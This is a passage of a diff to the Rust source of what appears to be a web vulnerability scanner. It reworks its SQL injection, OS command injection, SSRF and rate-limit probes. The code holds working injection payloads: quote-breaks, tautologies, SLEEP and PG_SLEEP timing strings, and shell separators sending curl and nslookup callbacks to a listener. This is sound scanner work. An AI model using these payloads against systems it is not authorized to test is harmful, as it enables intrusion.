-fn drop_param(url: &str, name: &str) -> String {
+pub(crate) fn drop_param(url: &str, name: &str) -> String {
     let Some((head, query)) = url.split_once('?') else {
         return url.to_string();
     };
@@ -2092,7 +2334,7 @@ fn drop_param(url: &str, name: &str) -> String {
         .split('&')
         .filter(|pair| {
             let k = pair.split_once('=').map(|(k, _)| k).unwrap_or(pair);
-            !k.eq_ignore_ascii_case(name)
+            !pct_decode(k).eq_ignore_ascii_case(name)
         })
         .collect();
     if kept.is_empty() {
@@ -2114,42 +2356,57 @@ fn drop_param(url: &str, name: &str) -> String {
 ///
 /// The distinction that matters is between authenticating and changing. A login
 /// form's `password` is one of the best SQL injection targets there is and must
-/// stay testable. A form carrying a password AND a confirmation of it, or a
-/// `new_password`/`password_new` pair, is not a login form. That pairing is the
+/// stay testable. A form carrying a password AND a confirmation of it, the same
+/// password twice under names that differ by a number, a prefix or how they say
+/// password, an old one beside another, or a `new_password`/`password_new` pair,
+/// is not a login form. That pairing is the
 /// whole rule, and it is deliberately narrow: nothing here guesses from a verb
 /// or a path, because a guess that skips an endpoint costs a real finding.
-fn changes_a_credential(names: &[String]) -> Option<String> {
-    let low: Vec<String> = names.iter().map(|n| n.to_ascii_lowercase()).collect();
-    let is_secret =
-        |n: &str| n.contains("password") || n.contains("passwd") || n.contains("secret");
-    let is_confirm = |n: &str| {
-        n.contains("conf")
-            || n.contains("confirm")
-            || n.contains("repeat")
-            || n.contains("retype")
-            || n.contains("again")
-            || n.contains("verify")
-            || n.ends_with("2")
-    };
-    let secret: Vec<&String> = low.iter().filter(|n| is_secret(n)).collect();
-    if secret.is_empty() {
-        return None;
-    }
-    // A secret paired with a confirmation of it: a change form, not a login.
-    if low.iter().any(|n| is_secret(n) && is_confirm(n)) {
-        return Some(secret[0].clone());
-    }
-    // `new_password` / `password_new` says so on its own.
-    if secret.iter().any(|n| n.contains("new")) {
-        return Some(
-            secret
+fn changes_a_credential(names: &[String]) -> bool {
+    // The secrets met so far, by what is left of their names without a number or a prefix.
+    let mut seen: HashMap<Vec<String>, String> = HashMap::new();
+    let fields: HashSet<String> = names
+        .iter()
+        .filter(|n| is_credential_field(n))
+        .map(|n| n.to_ascii_lowercase())
+        .collect();
+    names.iter().filter(|n| is_credential_field(n)).any(|name| {
+        let n = name.to_ascii_lowercase();
+        if ["conf", "repeat", "retype", "again", "verify", "new"]
+            .iter()
+            .any(|w| n.contains(w))
+        {
+            return true;
+        }
+        let words = action::words(name);
+        // A second one says that there is a first, whatever that is called.
+        if words.last().is_some_and(|w| w.ends_with('2'))
+            || words
                 .iter()
-                .find(|n| n.contains("new"))
-                .unwrap()
-                .to_string(),
-        );
-    }
-    None
+                .any(|w| w.ends_with('2') && is_credential_field(w))
+        {
+            return true;
+        }
+        if fields.len() > 1 && words.iter().any(|w| w == "old" || w == "current") {
+            return true;
+        }
+        // Symfony names the two of a pair `first` and `second`.
+        let marked = words
+            .last()
+            .is_some_and(|w| matches!(w.as_str(), "first" | "second" | "check"));
+        let bare = words[..words.len() - usize::from(marked)]
+            .iter()
+            .filter(|w| !matches!(w.as_str(), "re" | "c" | "r"))
+            .filter(|w| !w.chars().all(|c| c.is_ascii_digit()))
+            .map(|w| match copied(w) {
+                "password" | "passwd" | "passphrase" | "pwd" | "pass" | "pw" => "password",
+                copied if is_credential_field(w) => copied,
+                _ => w,
+            })
+            .map(str::to_string)
+            .collect();
+        seen.insert(bare, n.clone()).is_some_and(|first| first != n)
+    })
 }
 
 fn sites_for(ep: &InjEndpoint, varying: &VaryingPaths) -> Vec<Site> {
@@ -2246,11 +2503,7 @@ fn sites_for(ep: &InjEndpoint, varying: &VaryingPaths) -> Vec<Site> {
                 (f.name.clone(), base, f.ty.clone())
             })
             .collect();
-        let bmethod = if method == "GET" {
-            "POST".to_string()
-        } else {
-            method.clone()
-        };
+        let bmethod = ep.method_with_body();
         for f in &ep.body {
             let base = body
                 .iter()
@@ -2350,7 +2603,12 @@ type VaryingPaths = HashMap<String, HashMap<usize, Vec<String>>>;
 fn varying_path_indices(endpoints: &[InjEndpoint]) -> VaryingPaths {
     // key: host + segment count + the segments with position i blanked.
     let mut buckets: HashMap<(String, usize, usize, String), HashSet<String>> = HashMap::new();
-    for ep in endpoints {
+    // `/account/logout` beside `/account/profile` is an action and not another account, and
+    // a value kept here is requested in the place of its neighbour's.
+    for ep in endpoints
+        .iter()
+        .filter(|e| action::in_url(&e.url).is_none())
+    {
         let host = host_of(&ep.url);
         let path = path_only(&ep.url);
         let segs: Vec<&str> = path.split('/').collect();
@@ -2384,7 +2642,11 @@ fn varying_path_indices(endpoints: &[InjEndpoint]) -> VaryingPaths {
 
 fn host_of(url: &str) -> String {
     let after = url.split("://").nth(1).unwrap_or(url);
-    after.split('/').next().unwrap_or("").to_string()
+    after
+        .split(['/', '?', '#'])
+        .next()
+        .unwrap_or("")
+        .to_string()
 }
 
 fn looks_like_id_seg(seg: &str) -> bool {
@@ -2407,12 +2669,10 @@ fn looks_like_id_seg(seg: &str) -> bool {
 
 fn path_only(url: &str) -> String {
     let after = url.split("://").nth(1).unwrap_or(url);
-    let start = after.find('/').unwrap_or(after.len());
-    after[start..]
-        .split(['?', '#'])
-        .next()
-        .unwrap_or("")
-        .to_string()
+    // The query goes first: in `example.com?next=/login` the only slash is inside it.
+    let before_query = after.split(['?', '#']).next().unwrap_or("");
+    let start = before_query.find('/').unwrap_or(before_query.len());
+    before_query[start..].to_string()
 }
 
 /// Rebuild `url` with path segment `idx` replaced by the percent-encoded `value`.
@@ -2450,7 +2710,12 @@ async fn send_site(client: &Client, site: &Site, value: &str) -> Option<Resp> {
 }
 
 // ---------------------------------------------------------------- SQLi
-async fn probe_sqli(client: &Client, site: &Site, baseline: &Resp) -> Option<Value> {
+async fn probe_sqli(
+    client: &Client,
+    site: &Site,
+    baseline: &Resp,
+    more_rows: bool,
+) -> Option<Value> {
     // 1) error-based: an unbalanced quote yields a DB error the baseline lacks; a
     //    balanced-quote control must NOT error (else the app just always errors).
     let base = &site.base_value;
@@ -2478,72 +2743,92 @@ async fn probe_sqli(client: &Client, site: &Site, baseline: &Resp) -> Option<Val
             }
         }
     }
-    // 2) syntax-break differential: a lone quote/paren that breaks the SQL makes the app ERROR (5xx or
-    //    a stack-trace page), while a BALANCED control (doubled quote, or the same quote commented out)
-    //    does NOT. This catches the common case where the DB error is swallowed into a generic 500 /
-    //    custom error page, so `is_sql_error` never matches (e.g. an ASP.NET NullReference after the
-    //    query fails). Requiring the comment/doubled-quote to RECOVER separates SQLi from a back-end
-    //    that just 500s on any weird input (generic validation would reject the recovery form too).
+    // 2) syntax-break differential: a lone quote/paren makes the app ERROR (5xx or a stack-trace
+    //    page) while the doubled one does NOT. This catches the common case where the DB error is
+    //    swallowed into a generic 500 / custom error page, so `is_sql_error` never matches (e.g. an
+    //    ASP.NET NullReference after the query fails).
+    //
+    //    That much is also true of anything that only needs its quotes balanced: a search query
+    //    language, a shell-style tokeniser. So a value that is balanced and still not SQL, a bare
+    //    word between two literals, has to fail as well. A statement built by concatenation cannot
+    //    parse it; a parser that counts quotes has no objection.
+    let mut unhandled = None;
     if !is_server_error(baseline.status, &baseline.body) {
-        for (brk, comment) in [("'", "'-- -"), ("\"", "\"-- -"), (")", ")-- -")] {
-            let broken = send_site(client, site, &format!("{base}{brk}")).await;
-            let broke = broken
-                .as_ref()
-                .map(|r| is_server_error(r.status, &r.body))
-                .unwrap_or(false);
-            if !broke {
+        for brk in ["'", "\"", ")"] {
+            let breaks = async || {
+                send_site(client, site, &format!("{base}{brk}"))
+                    .await
+                    .is_some_and(|r| is_server_error(r.status, &r.body))
+            };
+            if !breaks().await {
                 continue;
             }
-            // Two independent recovery forms: doubled delimiter, and comment-out. Both must come back
-            // clean, and the break must reproduce, before we call it.
-            let doubled = format!("{base}{brk}{brk}");
-            let r_double = send_site(client, site, &doubled).await;
-            let r_comment = send_site(client, site, &format!("{base}{comment}")).await;
-            let again = send_site(client, site, &format!("{base}{brk}")).await;
-            let clean = |r: &Option<Resp>| {
-                r.as_ref()
-                    .map(|x| !is_server_error(x.status, &x.body))
-                    .unwrap_or(false)
+            // Doubling the quote is the minimal repair that PRESERVES the query's meaning: it
+            // stays inside the string literal, so the same rows match and the app takes the same
+            // code path. Commenting the rest out is no substitute: it can turn a query that
+            // matched nothing into one that matches a row, which the app then acts on and may
+            // fail over for reasons that are not SQL at all.
+            let Some(doubled) = send_site(client, site, &format!("{base}{brk}{brk}"))
+                .await
+                .filter(|r| !is_server_error(r.status, &r.body))
+            else {
+                continue;
             };
-            let repro = again
-                .as_ref()
-                .map(|x| is_server_error(x.status, &x.body))
-                .unwrap_or(false);
-            // The doubled delimiter is the mandatory recovery; the
-            // comment-out is corroboration when it agrees.
-            //
-            // Doubling the quote is the minimal repair that PRESERVES the
-            // query's meaning: it stays inside the string literal, so the same
-            // rows match and the app takes the same code path. Commenting the
-            // rest out CHANGES the meaning - it can turn a query that matched
-            // nothing into one that matches a row, after which the app acts on
-            // that row and may fail there for reasons that are not SQL at all.
-            // RailsGoat does exactly this: the commented form finds user 1 and
-            // then errors inside save!, while the doubled form matches no row
-            // and returns cleanly.
-            //
-            // Requiring both therefore loses real injections in any app that
-            // hides DB errors and does work after the query, which is most
-            // production software. Requiring the doubled form keeps the
-            // precision control that matters: a backend that merely errors on
-            // odd input would error on the doubled form too, since that also
-            // carries a delimiter.
-            if clean(&r_double) && repro {
-                return Some(finding(
-                    "sqli",
-                    "SQL injection (error-based, differential)",
-                    "high",
-                    site,
-                    format!(
-                        "An unbalanced `{brk}` in the {} triggered a server error while the balanced form returned normally{} -- the value breaks and re-balances a SQL statement, so it is injected unparameterised (the DB error is masked behind a generic error page).",
-                        site.where_label(),
-                        if clean(&r_comment) {
-                            ", as did the commented-out form"
-                        } else {
-                            " (the commented-out form did not, which is what happens when commenting the rest out makes the query match a row the app then acts on)"
+            // Did the word between two literals fail? None when it was not answered, or was
+            // refused with a status of its own: a filter that turns the value away says
+            // nothing about the parser behind it.
+            let word_fails = async |word: &str| {
+                let r = send_site(client, site, &format!("{base}{brk}{word}{brk}")).await?;
+                if is_server_error(r.status, &r.body) {
+                    return Some(true);
+                }
+                let taken = r.status == baseline.status
+                    || (r.status == doubled.status && matches!(r.status, 200..=399 | 404));
+                taken.then_some(false)
+            };
+            let mut word_between = word_fails(" cfx ").await;
+            if word_between.is_none() {
+                // The same value to SQL, for a filter that objects to the spaces.
+                word_between = word_fails("/**/cfx/**/").await;
+            }
+            if !breaks().await {
+                continue;
+            }
+            match word_between {
+                Some(true) => {
+                    return Some(finding(
+                        "sqli",
+                        "SQL injection (error-based, differential)",
+                        "high",
+                        site,
+                        format!(
+                            "An unbalanced `{brk}` in the {} triggered a server error and the doubled `{brk}{brk}` returned normally, while a balanced value that is not valid SQL (a bare word between two literals) failed as well -- the value breaks and re-balances a SQL statement, so it is injected unparameterised (the DB error is masked behind a generic error page).",
+                            site.where_label()
+                        ),
+                    ));
+                }
+                other => {
+                    let sql = match other {
+                        Some(_) => {
+                            "A balanced value that is not valid SQL returned normally too, so this does not point to SQL injection."
                         }
-                    ),
-                ));
+                        None => {
+                            "Whether that parser is SQL is not known: the balanced values that would tell, which are not valid SQL, were refused or not answered."
+                        }
+                    };
+                    unhandled.get_or_insert_with(|| {
+                        finding(
+                            "unhandled_input",
+                            "Unhandled input (unbalanced delimiter)",
+                            "low",
+                            site,
+                            format!(
+                                "An unbalanced `{brk}` in the {} triggered a server error, twice, and the doubled `{brk}{brk}` did not -- the value reaches a parser that needs the delimiter closed, and its error is not handled. {sql}",
+                                site.where_label()
+                            ),
+                        )
+                    });
+                }
             }
         }
     }
@@ -2556,55 +2841,55 @@ async fn probe_sqli(client: &Client, site: &Site, baseline: &Resp) -> Option<Val
     // normally returns NOTHING (search boxes, login fields), where the tautology is what reveals it.
     // The `/**/`-comment pair is a WAF-evasion variant of the numeric AND-pair: inline comments for
     // whitespace slip past filters that block ` AND `/`OR ` with spaces.
-    let pairs = [
-        (" AND 1=1", " AND 1=2"),
-        (" AND 1=1-- -", " AND 1=2-- -"),
-        ("/**/AND/**/1=1", "/**/AND/**/1=2"),
-        ("' AND '1'='1", "' AND '1'='2"),
-        ("' OR '1'='1", "' OR '1'='2"),
-        (" OR 1=1-- -", " OR 1=2-- -"),
+    // Kept in parts, so that a NOT can go in front of the comparison: see `Conditions`.
+    let mut pairs = vec![
+        (" AND ", "1=1", "1=2", ""),
+        (" AND ", "1=1", "1=2", "-- -"),
+        ("/**/AND/**/", "1=1", "1=2", ""),
+        ("' AND ", "'1'='1", "'1'='2", ""),
+        ("' OR ", "'1'='1", "'1'='2", ""),
+        (" OR ", "1=1", "1=2", "-- -"),
     ];
+    let held_back =
+        |payload: &str| !more_rows && (site.holds_a_list() || reaches_more_rows(payload));
+    pairs.retain(|(joined, _, _, end)| !held_back(joined) && !held_back(end));
     // Noise floor: sample the base once more and require the true/false split to clear its jitter, so
     // a page that just wobbles run-to-run (CSRF token, timestamp, ad slot) is not misread as an oracle.
-    let jitter = send_site(client, site, base)
-        .await
-        .map(|r| (r.body.len() as i64 - baseline.body.len() as i64).abs())
-        .unwrap_or(0);
-    let min_diff = (jitter * 3).max(24);
-    for (t, f) in pairs {
-        let rt = send_site(client, site, &format!("{base}{t}")).await;
-        let rf = send_site(client, site, &format!("{base}{f}")).await;
-        if let (Some(a), Some(b)) = (rt, rf) {
-            if boolean_differential(baseline, &a, &b, min_diff) {
-                let rt2 = send_site(client, site, &format!("{base}{t}")).await;
-                let rf2 = send_site(client, site, &format!("{base}{f}")).await;
-                if let (Some(a2), Some(b2)) = (rt2, rf2) {
-                    if boolean_differential(baseline, &a2, &b2, min_diff)
-                        && !inert_splits_the_same_way(client, site, base, t, f, baseline, min_diff)
-                            .await
-                    {
-                        return Some(finding(
-                            "sqli",
-                            "SQL injection (boolean-based blind)",
-                            "high",
-                            site,
-                            format!(
-                                "A tautology and a contradiction injected into the {} produced consistently different result sets (true={} bytes, false={} bytes), indicating the value is evaluated inside a SQL query.",
-                                site.where_label(),
-                                a2.body.len(),
-                                b2.body.len()
-                            ),
-                        ));
-                    }
-                }
-            }
+    let mut normal = Normal::of(baseline, 24);
+    if let Some(r) = send_site(client, site, base).await {
+        normal.add(&r);
+    }
+    for (joined, holds, fails, end) in pairs {
+        let not = if joined.contains("/**/") {
+            "NOT/**/"
+        } else {
+            "NOT "
+        };
+        let value = |not: &str, clause: &str| json!(format!("{base}{joined}{not}{clause}{end}"));
+        let asked = Conditions {
+            plain: (value("", holds), value("", fails)),
+            negated: (value(not, fails), value(not, holds)),
+        };
+        if let Some((t, f)) = splits(client, site, &mut normal, &asked).await {
+            return Some(finding(
+                "sqli",
+                "SQL injection (boolean-based blind)",
+                "high",
+                site,
+                format!(
+                    "A tautology and a contradiction injected into the {} produced consistently different result sets (true={} bytes, false={} bytes), and with a NOT in front of both conditions the two answers changed places, indicating the value is evaluated inside a SQL query.",
+                    site.where_label(),
+                    t.body.len(),
+                    f.body.len()
+                ),
+            ));
         }
     }
     // 3) time-based blind. Cover the four major engines' delay primitives, not just MySQL/Postgres:
     // an ASP.NET / .aspx back-end is almost always MSSQL, which has neither SLEEP() nor pg_sleep() -
     // it needs `WAITFOR DELAY` (as a stacked statement), and Oracle needs DBMS_LOCK.SLEEP. Without
     // these, a blind SQLi on a SQL Server target is completely invisible to timing.
-    let payloads = [
+    let mut payloads = vec![
         // MySQL / MariaDB
         format!("' AND SLEEP({SLEEP_SECS})-- -"),
         format!("\" AND SLEEP({SLEEP_SECS})-- -"),
@@ -2620,10 +2905,22 @@ async fn probe_sqli(client: &Client, site: &Site, baseline: &Resp) -> Option<Val
         // Oracle
         format!("' AND DBMS_LOCK.SLEEP({SLEEP_SECS})-- -"),
     ];
+    if !more_rows {
+        // The quoted forms again, closing the literal instead of commenting out what
+        // follows it. WAITFOR has none: it is a statement of its own.
+        payloads.extend([
+            format!("' AND SLEEP({SLEEP_SECS}) AND '1'='1"),
+            format!("\" AND SLEEP({SLEEP_SECS}) AND \"1\"=\"1"),
+            format!(
+                "' AND {SLEEP_SECS}=(SELECT {SLEEP_SECS} FROM PG_SLEEP({SLEEP_SECS})) AND '1'='1"
+            ),
+        ]);
+    }
+    payloads.retain(|p| !held_back(p));
     // As in `probe_cmdi`: the bar comes from this host's own responses.
     let bar = match crate::probe::timing(&site.url, SLEEP_SECS, SLEEP_THRESHOLD_MS) {
         crate::probe::Timing::Above(ms) => ms,
-        crate::probe::Timing::Hopeless { .. } => return None,
+        crate::probe::Timing::Hopeless { .. } => return unhandled,
     };
     for p in payloads {
         let r = send_site(client, site, &format!("{base}{p}")).await;
@@ -2654,18 +2951,26 @@ async fn probe_sqli(client: &Client, site: &Site, baseline: &Resp) -> Option<Val
             }
         }
     }
-    None
+    unhandled
 }
 
 // ---------------------------------------------------------------- OS command injection
 async fn probe_cmdi(
     client: &Client,
     site: &Site,
+    more_rows: bool,
     oast: Option<&crate::oast::OastClient>,
     oob_reg: Option<&crate::oast::OastReg>,
     oob_queue: Option<&OobQueue>,
 ) -> Option<Value> {
     let base = &site.base_value;
+    // A `;` ends a SQL statement as well as a shell command, and a driver that runs
+    // several statements in one call runs the first one as cut. `|` starts a command
+    // in the same places.
+    let mut separators = vec![";", "|", "&&", "$(", "`"];
+    if !more_rows {
+        separators.retain(|sep| !reaches_more_rows(sep));
+    }
 
     // Fast, zero-FP oracle for the common reflected case: when the target echoes command output,
     // a shell-EVALUATED arithmetic marker shows up computed in the response, while the literal
@@ -2675,7 +2980,7 @@ async fn probe_cmdi(
     {
         let prod = CMDI_ECHO_A * CMDI_ECHO_B; // computed here; the target's shell must reproduce it
         let marker = format!("zZcx{prod}xcZz");
-        for sep in [";", "|", "&&", "$(", "`"] {
+        for &sep in &separators {
             let close = match sep {
                 "$(" => ")",
                 "`" => "`",
@@ -2703,26 +3008,10 @@ async fn probe_cmdi(
     // of the pass rather than waited on here. See `PendingOob`.
     if let (Some(oc), Some(reg), Some(q)) = (oast, oob_reg, oob_queue) {
         let (host, marker) = oc.host_marked(reg);
-        for sep in [";", "|", "&&", "$(", "`"] {
-            let close = if sep == "$(" {
-                ")"
-            } else if sep == "`" {
-                "`"
-            } else {
-                ""
-            };
-            let _ = send_site(
-                client,
-                site,
-                &format!("{base}{sep}{OOB_CURL} http://{host}/c{close}"),
-            )
-            .await;
-            let _ = send_site(
-                client,
-                site,
-                &format!("{base}{sep}{OOB_NSLOOKUP} {host}{close}"),
-            )
-            .await;
+        for &sep in &separators {
+            for command in call_home(sep, &host) {
+                let _ = send_site(client, site, &format!("{base}{command}")).await;
+            }
         }
         if let Ok(mut v) = q.lock() {
             v.push(PendingOob {
@@ -2733,10 +3022,11 @@ async fn probe_cmdi(
                     "critical",
                     site,
                     format!(
-                        "A shell metacharacter + `curl`/`nslookup` injected into the {} produced an out-of-band callback -- the value is executed by a shell.",
+                        "A shell metacharacter + `curl`/`nslookup` injected into the {} produced an out-of-band callback to a host name that only a shell could complete: the payload names it with an expression (`$((a*b))`, or `%OS%` on Windows) and the callback came with its value -- the value is executed by a shell.",
                         site.where_label()
                     ),
                 ),
+                needs: Needs::Shell,
             });
         }
     }
@@ -2746,7 +3036,7 @@ async fn probe_cmdi(
         crate::probe::Timing::Above(ms) => ms,
         crate::probe::Timing::Hopeless { .. } => return None,
     };
-    for sep in [";", "|", "&&", "$(", "`"] {
+    for sep in separators {
         let close = if sep == "$(" {
             ")"
         } else if sep == "`" {
@@ -2947,11 +3237,23 @@ async fn probe_ssrf(
         // browser following that redirect cannot be read as a fetch.
         return None;
     }
-    // Park it. One poll at the end of the pass decides whether the server
-    // actually fetched our listener.
+    // Park it. The callbacks read while the pass runs say at its end whether the
+    // server actually fetched our listener.
     if let Ok(mut v) = q.lock() {
+        let mut looked_up = finding(
+            "ssrf",
+            "Host name in a supplied URL looked up (out-of-band)",
+            "low",
+            site,
+            format!(
+                "The host name of a URL pointing at our out-of-band listener, supplied in the {}, was looked up, and no request followed. The server may be checking the address before it refuses it, or its outbound requests may be blocked. A fetch was not seen, so this is not a confirmed request forgery: see what the parameter does with an address the server can reach.",
+                site.where_label()
+            ),
+        );
+        looked_up["confidence"] = json!("tentative");
         v.push(PendingOob {
             marker,
+            needs: Needs::Request { looked_up },
             finding: finding(
                 "ssrf",
                 "Server-side request forgery (blind, OAST-confirmed)",
@@ -3190,10 +3492,102 @@ fn origin_of(url: &str) -> Option<String> {
 /// Sensitive endpoints where a missing rate limit is directly exploitable (credential stuffing,
 /// OTP/2FA brute-force, password-reset abuse, signup flooding). Scoped to these to stay high-signal
 /// rather than flagging every read endpoint that happens not to throttle.
-static SENSITIVE_PATH: &[&str] = &[
-    "login", "signin", "sign-in", "auth", "token", "otp", "mfa", "2fa", "twofa", "verify",
-    "password", "passwd", "reset", "forgot", "register", "signup", "sign-up", "recover",
+///
+/// These name such a flow wherever they stand in a word of the path, as in `/dologin`.
+static SENSITIVE_PART: &[&str] = &[
+    "login",
+    "password",
+    "passwd",
+    "forgot",
+    "signup",
+    "verify",
+    "recover",
+    "oauth",
+    "authentic",
 ];
+/// These are also part of ordinary words (authors, presets, footprint, designing), so they name
+/// one only as a whole word or at the end of one, as in `/sendotp`.
+static SENSITIVE_WORD: &[&str] = &[
+    "auth",
+    "authorize",
+    "token",
+    "tokens",
+    "otp",
+    "totp",
+    "mfa",
+    "2fa",
+    "twofa",
+    "verification",
+    "reset",
+    "register",
+    "registration",
+    "signin",
+];
+
+/// Does the path of `url` name one of those flows? The path alone: a host called
+/// `auth.example.com` or a query that carries a `csrf_token` says nothing about the endpoint.
+fn names_a_sensitive_flow(url: &str) -> bool {
+    path_only(url).split('/').any(|segment| {
+        let words = path_words(segment);
+        words.iter().any(|w| {
+            let named = |p: &&str| match *p {
+                "login" => names_a_login(w),
+                p => w.contains(p),
+            };
+            SENSITIVE_PART.iter().any(named)
+                || (!w.ends_with("preset") && SENSITIVE_WORD.iter().any(|s| w.ends_with(s)))
+        }) || words
+            .windows(2)
+            .any(|w| matches!(w.concat().as_str(), "signin" | "signup" | "login"))
+    })
+}
+
+/// Does `word` hold "login" as a word? `bloginfo`, `cataloginventory` and `dialoginput` hold
+/// it across the end of one word and the start of another.
+fn names_a_login(word: &str) -> bool {
+    // What follows the `in` of info, index, inventory, input, init, insert, install, internal
+    // and interface.
+    const ACROSS: &[&str] = &[
+        "dex", "ventory", "put", "it", "sert", "stall", "ternal", "terface",
+    ];
+    word.match_indices("login").any(|(at, login)| {
+        let after = &word[at + login.len()..];
+        let across =
+            matches!(after, "g" | "fo" | "fos") || ACROSS.iter().any(|end| after.starts_with(end));
+        !across
+    })
+}
+
+/// The words of a path segment or another name, lowercased: `resetPassword`, `reset-password` and
+/// `reset_password.php` all begin with `reset` and `password`. A number at the end of a word
+/// is not part of it: `signin2` is `signin`.
+pub(crate) fn path_words(segment: &str) -> Vec<String> {
+    let mut words = vec![String::new()];
+    let chars: Vec<char> = segment.chars().collect();
+    for (i, c) in chars.iter().enumerate() {
+        // A capital opens a word after a small letter, and before one: `verifyOTP`, `OTPVerify`.
+        // After a digit it takes two of them: `s3Delete`, and not `2FA` or `2Fa`.
+        let small = |at: usize| chars.get(at).is_some_and(char::is_ascii_lowercase);
+        let opens = c.is_ascii_uppercase()
+            && i > 0
+            && match chars[i - 1] {
+                before if before.is_ascii_lowercase() => true,
+                before if before.is_ascii_uppercase() => small(i + 1),
+                before => before.is_ascii_digit() && small(i + 1) && small(i + 2),
+            };
+        if opens || !c.is_ascii_alphanumeric() {
+            words.push(String::new());
+        }
+        if c.is_ascii_alphanumeric() {
+            words.last_mut().unwrap().push(c.to_ascii_lowercase());
+        }
+    }
+    for w in &mut words {
+        w.truncate(w.trim_end_matches(|c: char| c.is_ascii_digit()).len());
+    }
+    words.retain(|w| !w.is_empty());
+    words
+}
 
 /// An identity that cannot exist, for bursts that might trip a lockout.
 ///
@@ -3242,6 +3636,137 @@ fn is_identity_field(name: &str, value: &str) -> bool {
     )
 }
 
+/// What a `code` or a `token` that is meant for one person is called after.
+static CODE_FOR: &[&str] = &[
+    "otp",
+    "totp",
+    "mfa",
+    "2fa",
+    "sms",
+    "email",
+    "auth",
+    "login",
+    "security",
+    "verify",
+    "verification",
+    "confirm",
+    "confirmation",
+    "activation",
+    "reset",
+    "recovery",
+    "backup",
+];
+
+/// Is this the token by which an application knows its own form? It says nothing about who
+/// sends the form, and nobody guesses it.
+pub(crate) fn is_anti_forgery(name: &str) -> bool {
+    let n = name.to_ascii_lowercase();
+    [
+        "csrf",
+        "xsrf",
+        "authenticity",
+        "antiforgery",
+        "requestverificationtoken",
+    ]
+    .iter()
+    .any(|w| n.contains(w))
+        // Laravel's, and Symfony's `form[_token]`.
+        || n == "_token"
+        || n.ends_with("[_token]")
+}
+
+/// Is `name`, a field of a form that asks for a password, the form's own token under a name that
+/// [`is_anti_forgery`] cannot tell from another token's: `logintoken`, `user_token`, `form_key`?
+/// A bare `token` is one there, and an `otp_token` is a code.
+fn is_token_beside_a_password(name: &str) -> bool {
+    let words = path_words(name);
+    let ends_so = |w: &String| w.ends_with("token") || w.ends_with("nonce");
+    (words.last().is_some_and(ends_so) || words == ["form", "key"])
+        && (words.len() == 1 || !is_code_field(name))
+        && !is_credential_field(name)
+}
+
+/// Is this field a code someone was sent, as `otp`, `pin2` and `reset_token` are? A bare
+/// `code` or `token` counts, and not one of another kind: a `csrf_token`, a `country_code`.
+fn is_code_field(name: &str) -> bool {
+    let words = path_words(name);
+    match words.last().map(String::as_str) {
+        Some("pin" | "passcode" | "mfa" | "2fa") => true,
+        Some("code" | "token") => {
+            words.len() == 1 || CODE_FOR.contains(&words[words.len() - 2].as_str())
+        }
+        last => last.is_some_and(|w| w.ends_with("otp")),
+    }
+}
+
+/// Does a request to `url` with the fields `body` try something a sign-in flow would count: a
+/// password or a code that is filled in, or, where the request `acts` and asks for neither, an
+/// account to act on? Loading the page of a form tries nothing, and neither does sending the
+/// form in empty, with no more than its own token or with the name of a provider to sign in at.
+fn tries_something(url: &str, body: &[BodyField], acts: bool) -> bool {
+    let fields = fields_asked(url, body);
+    let filled = |(_, value): &&(String, String)| !value.is_empty();
+    if fields.iter().any(|(n, _)| is_credential_field(n)) {
+        return fields
+            .iter()
+            .filter(filled)
+            .any(|(n, _)| is_credential_field(n));
+    }
+    // All of them, since a `token` beside a code is most often the form's own.
+    if fields.iter().any(|(n, _)| is_code_field(n)) {
+        return fields
+            .iter()
+            .filter(|(n, _)| is_code_field(n))
+            .all(|f| filled(&f));
+    }
+    let on_an_account = fields
+        .iter()
+        .filter(filled)
+        .any(|(n, value)| is_identity_field(n, value));
+    let to_a_phone = || {
+        body.iter().any(|f| {
+            path_words(&f.name)
+                .iter()
+                .any(|w| PHONE.contains(&w.as_str()))
+        })
+    };
+    // `/resend-otp` takes the account from the session, so an empty request to it sends one.
+    let sends = || {
+        path_only(url)
+            .split('/')
+            .any(|s| path_words(s).iter().any(|w| w.contains("send")))
+    };
+    acts && (on_an_account || (all_filled("", body).unwrap_or(true) && (to_a_phone() || sends())))
+}
+
+/// The words of a field's name that say it holds the number of a phone.
+const PHONE: &[&str] = &["phone", "mobile", "msisdn", "tel", "telephone", "cell"];
+
+/// The fields a request to `url` with the fields `body` has, by name and value, besides the
+/// form's own token.
+fn fields_asked(url: &str, body: &[BodyField]) -> Vec<(String, String)> {
+    let mut fields = every_field(url, body);
+    fields.retain(|(n, _)| !is_anti_forgery(n));
+    fields
+}
+
+fn every_field(url: &str, body: &[BodyField]) -> Vec<(String, String)> {
+    let query = query_param_names(url).into_iter().map(|n| {
+        let value = current_value(url, &n).unwrap_or_default();
+        (n, value)
+    });
+    query
+        .chain(body.iter().map(|f| (f.name.clone(), f.value.clone())))
+        .collect()
+}
+
+/// Whether every field of a request to `url` with the fields `body` is filled in, the form's
+/// own token included, or `None` where it has no other.
+fn all_filled(url: &str, body: &[BodyField]) -> Option<bool> {
+    let filled = || every_field(url, body).iter().all(|(_, v)| !v.is_empty());
+    (!fields_asked(url, body).is_empty()).then(filled)
+}
+
 /// Replace identity fields in a query string with one that belongs to nobody.
 fn anonymise_query(url: &str) -> String {
     let Some((head, query)) = url.split_once('?') else {
@@ -3258,19 +3783,33 @@ fn anonymise_query(url: &str) -> String {
     format!("{head}?{}", rebuilt.join("&"))
 }
 
-/// Missing rate limiting on a sensitive flow (OWASP API4). Fire a short burst of the baseline
-/// request; if none are throttled (429 / 503 / Retry-After) the endpoint accepts unlimited attempts.
-/// Deduped per (method, path) so a burst runs once, not per param.
-async fn probe_ratelimit(client: &Client, ep: &InjEndpoint, seen: &SeenSet) -> Option<Value> {
-    let path_l = ep.url.to_lowercase();
-    if !SENSITIVE_PATH.iter().any(|k| path_l.contains(k)) {
+/// Missing rate limiting on a sensitive flow (OWASP API4). Send the baseline request twenty times
+/// in a row; when every answer is the first one again, nothing counted the attempts. A limiter does
+/// not have to say 429: it can lock the caller out with a 403, a 423 or a page of its own, and each
+/// of those is a change of answer partway through. Deduped per (method, path) so a burst runs once,
+/// not per param.
+async fn probe_ratelimit(
+    client: &Client,
+    ep: &InjEndpoint,
+    seen: &SeenSet,
+    tx: &mpsc::UnboundedSender<Value>,
+) -> Option<Value> {
+    if !names_a_sensitive_flow(&ep.url) {
         return None;
     }
-    let key = format!("{} {}", ep.method.to_uppercase(), ep.url);
-    if !seen_once(seen, key) {
+    let host = host_of(&ep.url);
+    // Under a rate cap the requests go out as far apart as the cap says, so the target's own
+    // limit is never reached and its absence cannot be told from its presence.
+    if transport::limit::capped_url(&ep.url) {
+        if seen_once(seen, format!("capped {host}")) {
+            let _ = tx.send(json!({"type":"log","message": format!(
